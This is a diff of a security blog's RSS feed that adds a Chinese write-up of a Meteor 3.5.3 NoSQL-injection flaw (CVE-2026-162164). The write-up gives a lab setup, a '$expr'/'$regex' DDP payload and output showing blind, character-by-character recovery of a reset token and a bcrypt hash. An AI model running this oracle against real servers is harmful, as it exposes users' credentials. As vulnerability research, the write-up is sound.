@@ -5,8 +5,8 @@
         <link>https://blog.wxl.pw</link>
         <description>娃娃团队官方博客（娃娃團隊官方部落格）：聚焦資安研究、CVE 漏洞分析、二進位逆向、Linux 與 Node.js 核心底層技術、AI 工具與工程實踐，支援繁簡體中文閱讀。</description>
         <language>zh-CN</language>
-        <pubDate>Wed, 30 Dec 2026 23:52:52 +0000</pubDate>
-        <lastBuildDate>Wed, 30 Dec 2026 23:52:52 +0000</lastBuildDate>
+        <pubDate>Thu, 31 Dec 2026 00:14:33 +0000</pubDate>
+        <lastBuildDate>Thu, 31 Dec 2026 00:14:33 +0000</lastBuildDate>
         <category>CVE-2026-157642</category>
         <category>重置</category>
         <category>Adminer</category>
@@ -17,27 +17,31 @@
         <category>NUL byte</category>
         <category>RCE</category>
         <category>漏洞复现</category>
-        <category>CVE-2026-159651</category>
-        <category>anacron</category>
-        <category>供应链后门</category>
-        <category>恶意代码分析</category>
         <category>漏洞分析</category>
         <category>CVE-2026-133554</category>
         <category>Ash</category>
         <category>Elixir</category>
         <category>授权绕过</category>
+        <category>CVE-2026-159651</category>
+        <category>anacron</category>
+        <category>供应链后门</category>
+        <category>恶意代码分析</category>
         <category>CVE-2026-143665</category>
         <category>Linux内核</category>
         <category>BLKSECDISCARD</category>
         <category>页缓存</category>
         <category>块设备</category>
-        <category>Cacti</category>
-        <category>nginx</category>
-        <category>PHP-FPM</category>
         <category>CVE-2026-159595</category>
         <category>BlueZ</category>
         <category>SDP</category>
         <category>堆越界</category>
+        <category>Cacti</category>
+        <category>nginx</category>
+        <category>PHP-FPM</category>
+        <category>CVE-2026-160227</category>
+        <category>CodeFever</category>
+        <category>TOTP</category>
+        <category>session</category>
         <category>CVE-2026-161349</category>
         <category>Cua</category>
         <category>OCI</category>
@@ -45,10 +49,6 @@
         <category>CVE-2026-145930</category>
         <category>kTLS</category>
         <category>page-cache</category>
-        <category>CVE-2026-160227</category>
-        <category>CodeFever</category>
-        <category>TOTP</category>
-        <category>session</category>
         <category>CVE-2026-159443</category>
         <category>facileManager</category>
         <category>SQL注入</category>
@@ -93,6 +93,10 @@
         <category>Memos</category>
         <category>CEL</category>
         <category>SQLite</category>
+        <category>CVE-2026-162164</category>
+        <category>Meteor</category>
+        <category>NoSQL注入</category>
+        <category>盲注</category>
         <category>Mojolicious</category>
         <category>Perl</category>
         <category>HTTP</category>
@@ -113,14 +117,14 @@
         <category>TLS 1.3</category>
         <category>CVE-2026-141128</category>
         <category>事件驱动</category>
-        <category>CVE-2026-161188</category>
-        <category>Nginx UI</category>
-        <category>cosy</category>
         <category>node-forge</category>
         <category>X.509</category>
         <category>证书校验</category>
         <category>CVE-2026-161164</category>
         <category>JavaScript</category>
+        <category>CVE-2026-161188</category>
+        <category>Nginx UI</category>
+        <category>cosy</category>
         <category>CVE-2026-143945</category>
         <category>V8</category>
         <category>UAF</category>
@@ -130,10 +134,6 @@
         <category>uhttpd</category>
         <category>libubox</category>
         <category>越界写</category>
-        <category>CVE-2026-162399</category>
-        <category>Pacemaker</category>
-        <category>resource-agents</category>
-        <category>Redis</category>
         <category>Pendlock</category>
         <category>免杀对抗</category>
         <category>环境密钥</category>
@@ -172,12 +172,80 @@
         <category>X509_verify_cert</category>
         <category>证书链</category>
         <category>系统</category>
+        <category>CVE-2026-162399</category>
+        <category>Pacemaker</category>
+        <category>resource-agents</category>
+        <category>Redis</category>
         <category>更新</category>
         <category>蓝屏</category>
-        <category>网络</category>
         <category>声音</category>
+        <category>网络</category>
         <category>重装</category>
         <category>线路</category>
+        <item>
+            <guid isPermalink="true">https://blog.wxl.pw/2026/12/31/meteor-requestlogintokenforuser-selector-expr-oracle/</guid>
+            <title>Meteor 3.5.3 的免密登录方法少了一次 check，一个 $expr 选择器就能逐位读出密码哈希</title>
+            <link>https://blog.wxl.pw/2026/12/31/meteor-requestlogintokenforuser-selector-expr-oracle/</link>
+            <category>漏洞分析</category>
+            <category>CVE-2026-162164</category>
+            <category>Meteor</category>
+            <category>NoSQL注入</category>
+            <category>盲注</category>
+            <pubDate>Thu, 31 Dec 2026 00:14:33 +0000</pubDate>
+            <description><![CDATA[ &lt;h2 id=&#34;requestlogintokenforuser-的第一行没有-check&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#requestlogintokenforuser-的第一行没有-check&#34;&gt;#&lt;/a&gt; requestLoginTokenForUser 的第一行没有 check&lt;/h2&gt;
+&lt;p&gt;Meteor 3.5.3 的  &lt;code&gt;packages/accounts-passwordless/passwordless_server.js&lt;/code&gt;  第 117 行，方法长这样：&lt;/p&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;Meteor.methods(&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  requestLoginTokenForUser: &lt;span class=&#34;keyword&#34;&gt;async&lt;/span&gt; (&amp;#123; selector, userData, options = &amp;#123;&amp;#125; &amp;#125;) =&amp;gt; &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;let&lt;/span&gt; user = &lt;span class=&#34;keyword&#34;&gt;await&lt;/span&gt; Accounts._findUserByQuery(selector, &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      fields: &amp;#123; &lt;span class=&#34;attr&#34;&gt;emails&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;1&lt;/span&gt; &amp;#125;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#125;);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;参数直接解构，没有  &lt;code&gt;check()&lt;/code&gt; 。同一批账号方法里  &lt;code&gt;login&lt;/code&gt; 、 &lt;code&gt;resetPassword&lt;/code&gt; 、 &lt;code&gt;forgotPassword&lt;/code&gt;  都先过参数校验，只有这个免密登录入口没做。 &lt;code&gt;selector&lt;/code&gt;  可以是任意形状的对象，一路走到  &lt;code&gt;accounts_server.js&lt;/code&gt;  第 338 行的  &lt;code&gt;_findUserByQuery&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (query.id) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  user = &lt;span class=&#34;keyword&#34;&gt;await&lt;/span&gt; Meteor.users.findOneAsync(query.id, &lt;span class=&#34;built_in&#34;&gt;this&lt;/span&gt;._addDefaultFieldSelector(options));&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;query.id&lt;/code&gt;  原样当成 Mongo 选择器。把  &lt;code&gt;id&lt;/code&gt;  的值换成  &lt;code&gt;&amp;#123;$expr: ...&amp;#125;&lt;/code&gt; ，服务器就会拿这个谓词去  &lt;code&gt;users&lt;/code&gt;  集合上求值：命中就继续往下走，写  &lt;code&gt;services.passwordless&lt;/code&gt; 、发登录令牌邮件、返回 result；没命中就  &lt;code&gt;Accounts._handleError(&#39;User not found&#39;)&lt;/code&gt; ，客户端收到 403。两个分支只差一个错误码，这就是一位答案。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;div class=&#34;note info&#34;&gt;
+&lt;p&gt;CVE-2026-162164 的公告把影响写成「用 500 和 403 的差异做布尔盲注，读回密码重置 token 和 TOTP 密钥」。两种错误码都实测到了： &lt;code&gt;forbidClientAccountCreation&lt;/code&gt;  打开时，未命中是 403；允许创建账号时，未命中会走到  &lt;code&gt;createUser(undefined)&lt;/code&gt; ，解构  &lt;code&gt;userData&lt;/code&gt;  时抛 TypeError，客户端看到 500。&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;options&lt;/code&gt;  这个参数同样没被检查：3.5.3 里只读  &lt;code&gt;options.userCreationDisabled&lt;/code&gt;  一个字段，别的字段传什么都被忽略；3.5.5 的  &lt;code&gt;Match.Maybe(Object)&lt;/code&gt;  也只是把它约束成对象。&lt;/p&gt;
+&lt;/div&gt;
+&lt;h2 id=&#34;靶场minimal-app-加一个-mongodb-50&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#靶场minimal-app-加一个-mongodb-50&#34;&gt;#&lt;/a&gt; 靶场：minimal app 加一个 MongoDB 5.0&lt;/h2&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;meteor create --minimal app353 --release 3.5.3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;built_in&#34;&gt;cd&lt;/span&gt; app353&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;meteor add accounts-passwordless accounts-password mongo ddp-rate-limiter&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;accounts-passwordless&lt;/code&gt;  只装了  &lt;code&gt;accounts-base&lt;/code&gt;  依赖； &lt;code&gt;accounts-password&lt;/code&gt;  和  &lt;code&gt;ddp-rate-limiter&lt;/code&gt;  是后面测重置 token 与限速用的。起服务时踩了一个坑：3.5.3 的 dev bundle 里那份 mongod 要  &lt;code&gt;GLIBC_2.34&lt;/code&gt; ，Debian 11 只有 2.31，直接起不来（ &lt;code&gt;libcrypto.so.3: cannot open shared object file&lt;/code&gt; ）。单独下  &lt;code&gt;mongodb-linux-x86_64-debian11-5.0.28&lt;/code&gt; ，用  &lt;code&gt;MONGO_URL&lt;/code&gt;  指过去就正常了：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;mongod --dbpath ./mdb --port 27017 --bind_ip 127.0.0.1 --fork --logpath ./mongod.log&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;MONGO_URL=mongodb://127.0.0.1:27017/meteor meteor run --port 3100&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;启动脚本里造一个受害者账号，把重置 token 和 bcrypt 哈希写进  &lt;code&gt;services&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;const&lt;/span&gt; id = &lt;span class=&#34;keyword&#34;&gt;await&lt;/span&gt; Accounts.createUser(&amp;#123; &lt;span class=&#34;attr&#34;&gt;username&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;victim&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;email&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;victim@example.test&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;password&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;x&amp;#x27;&lt;/span&gt; &amp;#125;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;await&lt;/span&gt; Meteor.users.updateAsync(id, &amp;#123; &lt;span class=&#34;attr&#34;&gt;$set&lt;/span&gt;: &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;string&#34;&gt;&amp;#x27;services.password.reset&amp;#x27;&lt;/span&gt;: &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    token: &lt;span class=&#34;string&#34;&gt;&amp;#x27;9f3a7c21d4e08b6a5c2f1e7d0b9a4c68&amp;#x27;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    tokenExpires: &lt;span class=&#34;keyword&#34;&gt;new&lt;/span&gt; &lt;span class=&#34;built_in&#34;&gt;Date&lt;/span&gt;(&lt;span class=&#34;built_in&#34;&gt;Date&lt;/span&gt;.now() + &lt;span class=&#34;number&#34;&gt;3600&lt;/span&gt; * &lt;span class=&#34;number&#34;&gt;1000&lt;/span&gt;),&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    email: &lt;span class=&#34;string&#34;&gt;&amp;#x27;victim@example.test&amp;#x27;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &amp;#125;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125; &amp;#125;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;Accounts._onCreateLoginTokenHook = &lt;span class=&#34;function&#34;&gt;() =&amp;gt;&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;false&lt;/span&gt;;   &lt;span class=&#34;comment&#34;&gt;// 关掉登录令牌邮件，方便反复打&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;h2 id=&#34;四十行-ddp-客户端&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#四十行-ddp-客户端&#34;&gt;#&lt;/a&gt; 四十行 DDP 客户端&lt;/h2&gt;
+&lt;p&gt;Node 26 自带全局 WebSocket，不用装  &lt;code&gt;ddp&lt;/code&gt;  包。握手一帧  &lt;code&gt;connect&lt;/code&gt; ，之后一帧  &lt;code&gt;method&lt;/code&gt;  对应一帧  &lt;code&gt;result&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;ws.send(&lt;span class=&#34;built_in&#34;&gt;JSON&lt;/span&gt;.stringify(&amp;#123; &lt;span class=&#34;attr&#34;&gt;msg&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;connect&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;version&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;1&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;support&lt;/span&gt;: [&lt;span class=&#34;string&#34;&gt;&amp;#x27;1&amp;#x27;&lt;/span&gt;] &amp;#125;));&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;ws.send(&lt;span class=&#34;built_in&#34;&gt;JSON&lt;/span&gt;.stringify(&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  msg: &lt;span class=&#34;string&#34;&gt;&amp;#x27;method&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;id&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;1&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;method&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;requestLoginTokenForUser&amp;#x27;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  params: [&amp;#123; &lt;span class=&#34;attr&#34;&gt;selector&lt;/span&gt;: &amp;#123; &lt;span class=&#34;attr&#34;&gt;id&lt;/span&gt;: &amp;#123; &lt;span class=&#34;attr&#34;&gt;$expr&lt;/span&gt;: &amp;#123; &lt;span class=&#34;attr&#34;&gt;$regexMatch&lt;/span&gt;: &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    input: &lt;span class=&#34;string&#34;&gt;&amp;#x27;$services.password.reset.token&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;attr&#34;&gt;regex&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;#x27;^9f3a&amp;#x27;&lt;/span&gt; &amp;#125; &amp;#125; &amp;#125; &amp;#125; &amp;#125;],&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;));&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;未登录连接上跑一遍，正常路径和注入路径的结果：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;email=victim    -&amp;gt; ok (16.1 ms)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;email=nobody    -&amp;gt; 403 Something went wrong. Please check your credentials. (7.9 ms)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;id=plain string -&amp;gt; 403 Something went wrong. Please check your credentials. (3.0 ms)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;id=&amp;#123;$expr eq 9&amp;#125; -&amp;gt; ok (7.7 ms)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;id=&amp;#123;$expr eq 0&amp;#125; -&amp;gt; 403 Something went wrong. Please check your credentials. (3.0 ms)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;id&lt;/code&gt;  传普通字符串照样是 403，只有包成  &lt;code&gt;$expr&lt;/code&gt;  谓词时才出现「命中即成功」的差别。再把账号创建开关切一下，未命中的错误码从 403 变成 500（6.4 ms），与公告写的两个码对得上。&lt;/p&gt;
+&lt;h2 id=&#34;username-分支也吃操作符对象&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#username-分支也吃操作符对象&#34;&gt;#&lt;/a&gt; username 分支也吃操作符对象&lt;/h2&gt;
+&lt;p&gt;公告只写了  &lt;code&gt;selector.id&lt;/code&gt;  和  &lt;code&gt;$expr&lt;/code&gt; 。同一个方法里  &lt;code&gt;username&lt;/code&gt;  那条分支也没校验：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;username &amp;#123;$regex:^v&amp;#125; -&amp;gt; ok (matched) 6.8ms&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;username &amp;#123;$regex:^q&amp;#125; -&amp;gt; 500 Internal server error 4.3ms&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;_findUserByQuery&lt;/code&gt;  对 username 拼的是  &lt;code&gt;selector[fieldName] = fieldValue&lt;/code&gt; ，fieldValue 是对象也照单全收。命中就返回 ok；未命中会进  &lt;code&gt;_selectorForFastCaseInsensitiveLookup&lt;/code&gt; ，那里对对象调  &lt;code&gt;.toLowerCase()&lt;/code&gt;  抛 TypeError，客户端看到 500。所以 username 也能做前缀盲注，连  &lt;code&gt;$expr&lt;/code&gt;  都不用，一个  &lt;code&gt;$regex&lt;/code&gt;  就够；命中之后同样会写  &lt;code&gt;services.passwordless&lt;/code&gt; 、发登录令牌邮件。email 分支走不通：命中之后  &lt;code&gt;selector.email.toLowerCase()&lt;/code&gt;  先抛异常，命中与未命中都是 500，分不出差别。&lt;/p&gt;
+&lt;h2 id=&#34;逐位读回bcrypt-也行&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#逐位读回bcrypt-也行&#34;&gt;#&lt;/a&gt; 逐位读回，bcrypt 也行&lt;/h2&gt;
+&lt;p&gt;每个字符用二分：16 个 hex 字符做 4 次「这个位置是否落在前半段」的谓词。32 位 token 一共 128 次调用：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;recovered $services.password.reset.token = 9f3a7c21d4e08b6a5c2f1e7d0b9a4c68&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;queries=128 elapsed=0.48s (265.6 q/s)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;换成 60 个字符的 bcrypt 哈希，字母表换成 65 个字符（含  &lt;code&gt;$&lt;/code&gt;   &lt;code&gt;.&lt;/code&gt;   &lt;code&gt;/&lt;/code&gt; ），每位 7 次谓词，361 次调用：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;recovered $services.password.bcrypt = $2b$10$R9or9DfjC21gAJtSoqFtFezjh5N7jYHOPkwmRK/rZ5wvTHs67ez7a&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;queries=361 elapsed=0.71s (505.6 q/s)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;两次都在同一条未登录连接上跑完，中途没有重连，也没有换 session。&lt;/p&gt;
+&lt;p&gt;这一条比公告写的宽：公告只点名重置 token 和 TOTP 密钥，但  &lt;code&gt;$expr&lt;/code&gt;  能对 user 文档上的任意字段做谓词。bcrypt 哈希读出来就能离线跑字典， &lt;code&gt;profile&lt;/code&gt; 、角色、绑定手机号这类私有字段也是同一个读法。谓词里能用的不止  &lt;code&gt;$regexMatch&lt;/code&gt; ， &lt;code&gt;$eq&lt;/code&gt; 、 &lt;code&gt;$substrCP&lt;/code&gt; 、 &lt;code&gt;$gt&lt;/code&gt;  都能直接比。二分次数也能直接算：16 个字符的字母表每位 4 次，65 个字符的字母表平均 6 次（60 位实测 361 次），越长的秘密只是多花几秒。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798675921433-qe3kb-meteor_oracle_chain.png?v=2&#34; alt=&#34;一次 $expr 调用的链路&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;没有限速命中还有副作用&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#没有限速命中还有副作用&#34;&gt;#&lt;/a&gt; 没有限速，命中还有副作用&lt;/h2&gt;
+&lt;p&gt;3.5.3 的默认限速规则在  &lt;code&gt;accounts_server.js&lt;/code&gt;  第 1485 行，名字只匹配四个方法：&lt;/p&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;name: &lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;params&#34;&gt;name&lt;/span&gt; =&amp;gt;&lt;/span&gt; [&lt;span class=&#34;string&#34;&gt;&amp;#x27;login&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;#x27;createUser&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;#x27;resetPassword&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;#x27;forgotPassword&amp;#x27;&lt;/span&gt;].includes(name),&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;requestLoginTokenForUser&lt;/code&gt;  不在名单里。同一条连接连发 200 次：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;200 calls in 0.77s = 258.4 calls/s; ok=0; errors=&amp;#123;&amp;quot;403&amp;quot;:200&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;一个 429 都没有。3.5.5 才把它加进 5 次 / 10 秒的默认规则；那条规则带 connectionId 匹配器，按连接计数，换一条连接计数就重新开始。&lt;/p&gt;
